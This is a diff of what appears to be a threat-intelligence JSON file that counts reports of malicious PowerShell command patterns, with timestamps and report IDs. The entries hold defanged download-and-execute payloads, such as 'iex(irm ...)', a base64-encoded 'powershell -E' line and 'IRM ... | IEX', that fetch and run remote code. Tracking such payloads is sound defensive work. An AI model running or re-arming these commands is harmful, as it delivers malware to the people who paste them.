@@ -933,6 +933,24 @@
     ]
   },
   {
+    "Pattern": "iex(irm <URL>)",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 6,
+    "FirstSeen": "2026-12-15T17:26:23.546000+00:00",
+    "LastSeen": "2026-12-15T23:31:06.581000+00:00",
+    "ReportIds": [
+      "cmxoz3w8h17lr0oml1f19bx0w",
+      "cmxp01qrh17mp0oml68xntb5u",
+      "cmxp01r5j17mq0omlx77ikgzl",
+      "cmxp1xp8u17sw0omlc9dakf86",
+      "cmxp2gca517v60oml3iq8sm0u",
+      "cmxpc4xbr00090oml3n5l5kpw"
+    ],
+    "PayloadExamples": [
+      "iex(irm nersdeoyioyrpr[.]com/h)"
+    ]
+  },
+  {
     "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
     "DistinctPayloadCount": 1,
     "ReportCount": 6,
@@ -982,23 +1000,6 @@
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
-    ]
-  },
-  {
-    "Pattern": "iex(irm <URL>)",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 5,
-    "FirstSeen": "2026-12-15T17:26:23.546000+00:00",
-    "LastSeen": "2026-12-15T19:00:03.017000+00:00",
-    "ReportIds": [
-      "cmxoz3w8h17lr0oml1f19bx0w",
-      "cmxp01qrh17mp0oml68xntb5u",
-      "cmxp01r5j17mq0omlx77ikgzl",
-      "cmxp1xp8u17sw0omlc9dakf86",
-      "cmxp2gca517v60oml3iq8sm0u"
-    ],
-    "PayloadExamples": [
-      "iex(irm nersdeoyioyrpr[.]com/h)"
     ]
   },
   {
